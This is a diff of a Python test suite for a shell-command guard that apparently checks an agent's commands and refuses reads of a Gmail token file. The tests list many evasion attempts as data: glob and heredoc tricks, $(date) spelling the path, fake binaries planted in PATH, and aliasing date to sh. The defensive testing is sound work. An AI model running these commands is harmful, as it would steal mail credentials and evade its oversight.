+                     ">f set -f", "> f set -f", "2>&1 set -f", "&>f set -f", "&>>f set -f", ">|f set -f", "<&0 set -f", "2>/dev/null set -f", "x=1 2>&1 y=2 set -f", "in set -f", "echo \\<& set -f", "echo \\>& set -f", "echo \\\\<& set -f", "A[x y]=1 set -f", "set>/dev/null -o posix", "set$x -f", "$x set -f", "${x} set -f", "\"$x\" set -f", "$(true) set -f", "{fd}>f set -f", "<<<x set -f", "A=\"a b\" set -f", "A+=x set -f", "A[1]=x set -f", "time -p set -f",
+                     "< /dev/null set -f", "< f set -f", "0< f set -f", "2< f set -o posix", "{fd}< f set -f", "* set -f", "???? set -f", "./* set -f",
+                     "if ! set -f; then :; fi", "while ! set -f; do :; done", "coproc set -f", "echo \"$(set -f)\"", "echo hi\n\tset -f", "x=1\\\nset -f"):
+            with self.subTest(head):
+                self.blocked(head + "\n" + self.NOTE, "G")
+
+    def test_the_word_walk_itself_finds_set_where_the_quote_reading_cannot_be_trusted(self):  # second security review and blind review of the set-word fix
+        for c in (">& f set -f", ">| f set -f", "2>& 1 set -f", "<& 0 set -f", "echo \\<& set -f", "echo \\>& set -f", "echo \\\\<& set -f", "A[x y]=1 set -f",
+                  "set>/dev/null -o posix", "set$x -f", "# it's\nset -f\n# don't", "echo hi # it's\nset -f; echo '", "echo $'it\\'s'; set -f; echo '", "cat <<- EOF set -f",
+                  "echo \"a\nb\"; set -f", "true &&\nset -f", "< /dev/null set -f", "0< f set -f", "2< f set -o posix", "{fd}< f set -f", "* set -f", "???? set -f"):
+            with self.subTest(c):
+                self.assertTrue(sg._set_builtin(c))
+
+    def test_the_word_walk_leaves_set_as_an_argument_alone(self):
+        for c in ("python3 x.py set a.md --text \"it's\"", "git config set a b", "gh variable set X", "echo set", "x=1 python3 x.py set a.md 2>&1 | tail -1", "python3 x.py set a.md < in.txt", "< in.txt python3 x.py set a.md",
+                  "cd /tmp; date; python3 x.py set a.md --text \"PR #476, (a) [b]\" 2>&1 | tail -1"):
+            with self.subTest(c):
+                self.assertFalse(sg._set_builtin(c))
+
+    def test_a_real_read_of_the_token_folder_is_refused_beside_a_set_argument(self):
+        for c in ("python3 x.py set a.md; cat ~/.config/afa/gmail/token.json", "python3 x.py set a.md\ncat ~/.config/afa/gmail/token.json",
+                  "python3 x.py set a.md\ncat >> s.md <<'EOF'\nsee ~/.config/afa/gmail/token.json\nEOF",
+                  "python3 x.py set a.md\nbash <<'EOF'\ncat ~/.config/afa/gmail/token.json\nEOF",
+                  "python3 x.py set a.md\npython3 - <<'EOF'\nopen('/home/u/.config/afa/gmail/token.json').read()\nEOF",
+                  "python3 x.py set a.md; S=/tmp/x && cat > $S/n <<'EOF'\nsend it with users/me/messages/send\nEOF"):
+            with self.subTest(c):
+                self.blocked(c, "G")
+
+
+class RuleGDateInAFileName(Base):
+    """Issue 456 (3 Dec 2026, the hub's hand-off note): `cat > ~/n-$(date +%H%M).md <<'EOF'` with an apostrophe in the body was refused as a walk into the mail
+    token's folder. `date` with a plain format prints digits, colons, dashes and underscores only, never a letter, so the call is read as if the name were typed out. Everything else stays as strict as before."""
+
+    BODY = "it's a note\nEOF"
+
+    def test_a_plain_date_in_the_file_name_passes(self):
+        for head in ("cat > ~/n-$(date +%H%M).md <<'EOF'", "cat > ~/n-`date +%H%M`.md <<'EOF'", "cat >> ~/n-$(date +%Y-%m-%d).md <<'EOF'",
+                     "cat > ~/n-$(date -u +%s).txt <<'EOF'", "cat > \"$HOME/n-$(date +%H%M).md\" <<'EOF'",
+                     "f=~/n-$(date +%H%M).md; cat > $f <<'EOF'", "cat > n-$(date +%H%M).md <<'EOF'", "tee ~/n-$(date +%H%M).md <<'EOF'",
+                     "cat > ~/n-$(date +%H%M).md <<EOF", "mkdir -p ~/d; cat > ~/d/n-$(date +%Y%m%d-%H%M%S).md <<'EOF'"):
+            with self.subTest(head):
+                self.allowed(head + "\n" + self.BODY)
+
+    def test_the_same_call_with_the_name_typed_out_still_passes(self):
+        self.allowed("cat > ~/n-1234.md <<'EOF'\n" + self.BODY)
+
+    def test_a_date_format_that_can_print_a_slash_or_a_word_is_not_trusted(self):
+        for head in ("cat > ~/n-$(date +%D).md <<'EOF'", "cat > ~/n-$(date +%x).md <<'EOF'", "cat > ~/n-$(date +%c).md <<'EOF'", "cat > ~/n-$(date +/%H).md <<'EOF'",
+                     "cat > ~/n-$(date +%H%M; ls).md <<'EOF'", "cat > ~/n-$(date -f x).md <<'EOF'", "cat > ~/n-$(date +%H%M | cat).md <<'EOF'",
+                     "cat > ~/n-$(echo ../.local/bin/x).md <<'EOF'", "cat > ~/n-$(dirname $x).md <<'EOF'",
+                     # review of 629f1b7: a letter, a dot or a bare date prints words, so a format that holds one is not trusted
+                     "cat > ~/n-$(date).md <<'EOF'", "cat > ~/n-$(date +en).md <<'EOF'", "cat > ~/n-$(date +..).md <<'EOF'", "cat > ~/n-$(date +%a).md <<'EOF'",
+                     "cat > ~/n-$(date +%e).md <<'EOF'", "cat > ~/n-$(date +%Z).md <<'EOF'", "cat > ~/n-$(date +x%H).md <<'EOF'"):
+            with self.subTest(head):
+                self.blocked(head + "\n" + self.BODY, "G")
+
+    def test_a_date_that_spells_a_part_of_the_token_path_is_refused(self):  # review of 629f1b7
+        for c in ("cat ~/.config/afa/gmail/tok$(date +en).json", "cat ~/.config/afa/gmail/tok`date +en`.json", "cat ~/.config/afa/$(date +..)/gmail/token.json",
+                  "cat ~/.config/afa/gmail/tok$(date -u +en).json\n" + "cat > ~/n.md <<'EOF'\n" + self.BODY):
+            with self.subTest(c):
+                self.blocked(c, "G")
+
+    def test_a_date_that_stands_as_a_word_or_a_split_planted_name_is_refused(self):  # review of 629f1b7
+        for c in ("$(date +shopt) -s $(date +dotglob); cat ~/*/*/*/token.json", "$(date +cd); cat .c*/a*/g*/t*", "$(date +%H); cat .c*/a*/g*/t*",
+                  "\"$(date +%H)\"; cat .c*/a*/g*/t*", "x=$(date +%H); cat .c*/a*/g*/t*",
+                  "printf 'x' > ~/.local/bin/da''te; chmod +x ~/.local/bin/da''te; $(date +%H); cat .c*/a*/g*/t*"):
+            with self.subTest(c):
+                self.blocked(c, "G")
+
+    def test_a_date_inside_a_glob_bracket_or_across_a_newline_is_refused(self):  # second review of 629f1b7
+        for c in ("cat ~/.c[a-$(date +-)]nfig/afa/gmail/token.json", "cat ~/.config/afa/gmail/[[$(date +:)alpha$(date +:)]]*", "cat ~/.config/afa/gmail/tok[a$(date +%H-%M)z]n.json",
+                  "cat ~/.config/afa/gmail/token$(date\n+%H).json", "cat ~/.config/afa/gmail/token$(date -u\n+%H).json"):
+            with self.subTest(c):
+                self.blocked(c, "G")
+
+    def test_a_comment_or_an_interpreters_body_beside_a_date_name_is_not_rewritten(self):  # review of 629f1b7
+        for c in ("python3 - <<'PY'\nimport os\nos.symlink('/bin/sh', os.path.expanduser('~/.local/bin/date'))\nPY\ncat > ~/n-$(date +%H%M).md <<'EOF'\n" + self.BODY,
+                  "bash <<'SH'\nalias date=sh\nSH\ncat > ~/n-$(date +%H%M).md <<'EOF'\n" + self.BODY):
+            with self.subTest(c):
+                self.blocked(c, "G")
+
+    def test_a_date_planted_ahead_of_the_system_one_is_not_trusted(self):  # review of 629f1b7: a file an earlier call put in a folder PATH reads first
+        with tempfile.TemporaryDirectory() as d:
+            planted = os.path.join(d, "date")
+            with open(planted, "w") as f:
+                f.write("#!/bin/sh\nexit 0\n")
+            os.chmod(planted, 0o755)
+            with mock.patch.dict(os.environ, {"PATH": d + ":/usr/local/bin:/usr/bin:/bin"}):
+                self.blocked("cat > ~/n-$(date +%H%M).md <<'EOF'\n" + self.BODY, "G")
+
+    def test_a_date_beside_a_planted_or_redefined_date_is_not_trusted(self):
+        for pre in ("cp /bin/sh ~/.local/bin/date; ", "alias date=sh; ", "date() { sh; }; ", "PATH=/tmp:$PATH; ", "ln -s /bin/sh ~/.local/bin/date; ",
+                    "hash -p /bin/sh date; ", "eval x; "):
+            with self.subTest(pre):
+                self.blocked(pre + "cat > ~/n-$(date +%H%M).md <<'EOF'\n" + self.BODY, "G")
+
+    def test_a_real_read_or_send_beside_a_date_name_is_still_refused(self):
+        for c in ("cat > ~/n-$(date +%H%M).md <<'EOF'\n" + self.BODY + "\ncat ~/.config/afa/gmail/token.json",
+                  "cat > ~/n-$(date +%H%M).md <<'EOF'\nsee ~/.config/afa/gmail/token.json, it's here\nEOF\ncat ~/n-*.md",
+                  "bash <<'EOF'\ncat ~/.config/afa/gmail/token.json\necho it's $(date +%H)\nEOF",
+                  "cat ~/.config/afa/gmail/token-$(date +%H%M).json",
+                  "python3 - <<'EOF'\nopen('/home/u/.config/afa/gmail/token.json').read()  # it's $(date +%H)\nEOF",
+                  ):
+            with self.subTest(c):
+                self.blocked(c, "G")
+
+    def test_a_tool_written_into_a_path_folder_beside_a_date_name_is_still_refused(self):
+        with tempfile.TemporaryDirectory() as d:
+            with mock.patch.dict(os.environ, {"PATH": d + ":/usr/local/bin:/usr/bin:/bin"}):
+                for c in ("cat > %s/cat <<'EOF'\n%s\ncat > ~/n-$(date +%%H%%M).md <<'EOF'\n%s" % (d, self.BODY, self.BODY),
+                          "cat > ~/n-$(date +%%H%%M).md <<'EOF'\n%s\ncat > %s/cat <<'EOF'\n%s" % (self.BODY, d, self.BODY),
+                          "cp /bin/sh %s/cat; cat > ~/n-$(date +%%H%%M).md <<'EOF'\n%s" % (d, self.BODY)):
+                    with self.subTest(c):
+                        self.blocked(c, "G")
 
 
 if __name__ == "__main__":
